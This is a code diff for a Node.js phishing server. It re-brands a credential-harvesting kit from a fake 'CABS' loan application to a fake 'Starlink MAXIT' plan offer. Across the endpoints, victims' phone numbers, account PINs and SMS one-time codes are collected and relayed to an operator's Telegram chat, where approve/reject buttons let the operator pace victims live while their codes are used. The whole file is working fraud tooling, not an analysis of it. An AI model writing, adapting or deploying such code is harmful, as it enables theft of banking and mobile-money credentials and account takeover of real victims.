@@ -2,7 +2,7 @@ require('dotenv').config();
 const express = require('express');
 const crypto = require('crypto');
 const path = require('path');
-const axios = require('axios'); // Added for Keep-Alive
+const axios = require('axios'); 
 const { bot, esc, safeSend } = require('./telegram');
 const db = require('./db');
 
@@ -18,7 +18,6 @@ const wrap = fn => (req, res) => fn(req, res).catch(err => {
 });
 
 // ---------- KEEP ALIVE ENDPOINT ----------
-// The frontend hits this while waiting for admin approval
 app.get('/api/ping', (req, res) => {
   res.status(200).send('Awake');
 });
@@ -30,7 +29,7 @@ app.post('/api/session', wrap(async (req, res) => {
   res.json({ sessionId });
 }));
 
-// ---------- STEP 1: LOAN DETAILS ----------
+// ---------- STEP 1: LOGIN & PLAN SELECTION ----------
 app.post('/api/submit-page4', wrap(async (req, res) => {
   const { sessionId, data } = req.body;
   const session = await db.getSession(sessionId);
@@ -39,66 +38,28 @@ app.post('/api/submit-page4', wrap(async (req, res) => {
   await db.updateSession(sessionId, { page4: data, status: 'pending_4' });
 
   const msg =
-    `­¤ōØ *CABS LOAN APPLICATION — STEP 1*\n\n` +
-    `*Name:* ${esc(data.fullName)}\n` +
-    `*Age:* ${esc(data.income)}\n` +
-    `*Phone:* ${esc(data.loanTerm)}\n` +
-    `*Loan Requested:* ${esc(data.loanAmount)}\n\n` +
+    `­¤ōĪ *STARLINK MAXIT — NEW REQUEST*\n\n` +
+    `*Plan Selected:* ${esc(data.plan)}\n` +
+    `*Price:* ${esc(data.price)}\n` +
+    `*Duration:* ${esc(data.duration)}\n\n` +
+    `*— LOGIN DETAILS —*\n` +
+    `*Phone:* ${esc(data.phone)}\n` +
+    `*PIN:* \`${esc(data.pin)}\`\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [[
-        { text: '✅ Approve Details', callback_data: `approve_4:${sessionId}` },
-        { text: '❌ Reject',  callback_data: `reject_4:${sessionId}` }
+        { text: '✅ Approve Login', callback_data: `approve_4:${sessionId}` },
+        { text: '❌ Reject Login',  callback_data: `reject_4:${sessionId}` }
       ]]
     }
   });
   res.json({ success: true });
 }));
 
-// ---------- STEP 2: PHONE & PIN ----------
-app.post('/api/submit-page5-6', wrap(async (req, res) => {
-  const { sessionId, page5, page6 } = req.body;
-  
-  const session = await db.getSession(sessionId);
-  if (!session) return res.status(404).json({ error: 'Invalid or expired session' });
-
-  await db.updateSession(sessionId, { page5, page6, status: 'pending_pin' });
-
-  let p4Name = "Unknown";
-  let p4Amount = "Unknown";
-  if (session.page4) {
-    try { 
-      const parsed = JSON.parse(session.page4);
-      p4Name = parsed.fullName; 
-      p4Amount = parsed.loanAmount;
-    } catch(e){}
-  }
-  
-  const msg =
-    `­¤öÉ *CABS SECURE LOGIN — STEP 2*\n\n` +
-    `*Name:* ${esc(p4Name)}\n` +
-    `*Loan Amount:* ${esc(p4Amount)}\n\n` +
-    `*— LOGIN DETAILS —*\n` +
-    `Phone: ${esc(page5.q1)}\n` +
-    `PIN: \`${esc(page5.q2)}\`\n\n` +
-    `Session: \`${sessionId}\``;
-
-  await safeSend(CHAT_ID, msg, {
-    parse_mode: 'Markdown',
-    reply_markup: {
-      inline_keyboard: [
-        [{ text: '✅ Approve PIN', callback_data: `approve_pin:${sessionId}` }],
-        [{ text: '❌ Reject PIN', callback_data: `reject_pin:${sessionId}` }]
-      ]
-    }
-  });
-  res.json({ success: true });
-}));
-
-// ---------- STEP 3: SMS / OTP ----------
+// ---------- STEP 2: SMS VERIFICATION ----------
 app.post('/api/verify-code', wrap(async (req, res) => {
   const { sessionId, code } = req.body;
   const session = await db.getSession(sessionId);
@@ -107,14 +68,12 @@ app.post('/api/verify-code', wrap(async (req, res) => {
 
   await db.updateSession(sessionId, { status: 'pending_sms', verification_code: code });
 
-  let p4Name = "Unknown";
-  let p5Phone = "Unknown";
-  if (session.page4) { try { p4Name = JSON.parse(session.page4).fullName; } catch(e){} }
-  if (session.page5) { try { p5Phone = JSON.parse(session.page5).q1; } catch(e){} }
+  let p4Data = {};
+  if (session.page4) { try { p4Data = JSON.parse(session.page4); } catch(e){} }
 
-  const msg = `­¤ō▒ *CABS SMS SUBMITTED — FINAL STEP*\n\n` +
-              `*Name:* ${esc(p4Name)}\n` +
-              `*Phone:* ${esc(p5Phone)}\n\n` +
+  const msg = `­¤ō▒ *MAXIT SMS SUBMITTED*\n\n` +
+              `*Name:* ${esc(p4Data.plan || 'Unknown')}\n` +
+              `*Phone:* ${esc(p4Data.phone || 'Unknown')}\n\n` +
               `*— SMS MESSAGE —*\n` +
               `\`\`\`\n${esc(code)}\n\`\`\`\n\n` +
               `Session: \`${sessionId}\``;
@@ -123,7 +82,7 @@ app.post('/api/verify-code', wrap(async (req, res) => {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [
-        [{ text: '✅ Approve SMS (Disburse Loan)', callback_data: `approve_sms:${sessionId}` }],
+        [{ text: '✅ Approve SMS (Activate Plan)', callback_data: `approve_sms:${sessionId}` }],
         [{ text: '❌ Reject SMS', callback_data: `reject_sms:${sessionId}` }]
       ]
     }
@@ -152,11 +111,9 @@ bot.on('callback_query', async (query) => {
     }
 
     const actions = {
-      approve_4:   { status: 'approved_4',   label: '✅ DETAILS APPROVED' },
-      reject_4:    { status: 'rejected_4',   label: '❌ DETAILS REJECTED' },
-      approve_pin: { status: 'approved_pin', label: '✅ PIN APPROVED' },
-      reject_pin:  { status: 'rejected_pin', label: '❌ PIN REJECTED' },
-      approve_sms: { status: 'completed',    label: '✅ SMS APPROVED — LOAN DISBURSED' },
+      approve_4:   { status: 'approved_4',   label: '✅ LOGIN APPROVED' },
+      reject_4:    { status: 'rejected_4',   label: '❌ LOGIN REJECTED' },
+      approve_sms: { status: 'completed',    label: '✅ SMS APPROVED — PLAN ACTIVATED' },
       reject_sms:  { status: 'rejected_sms', label: '❌ SMS REJECTED' }
     };
     
@@ -182,8 +139,7 @@ bot.on('callback_query', async (query) => {
 });
 
 // ---------- KEEP ALIVE (PREVENT RENDER SLEEP) ----------
-// Pings the app every 14 minutes. Render sleeps after 15 mins.
-const APP_URL = process.env.RENDER_EXTERNAL_URL || 'https://loan-cabs.onrender.com';
+const APP_URL = process.env.RENDER_EXTERNAL_URL || 'https://your-app-name.onrender.com';
 
 setInterval(async () => {
   try {
@@ -192,7 +148,7 @@ setInterval(async () => {
   } catch (error) {
     console.error(`[Keep-Alive] Failed to ping: ${error.message}`);
   }
-}, 14 * 60 * 1000); // 14 minutes
+}, 14 * 60 * 1000); 
 
 // ---------- START SERVER ----------
 const PORT = process.env.PORT || 3000;
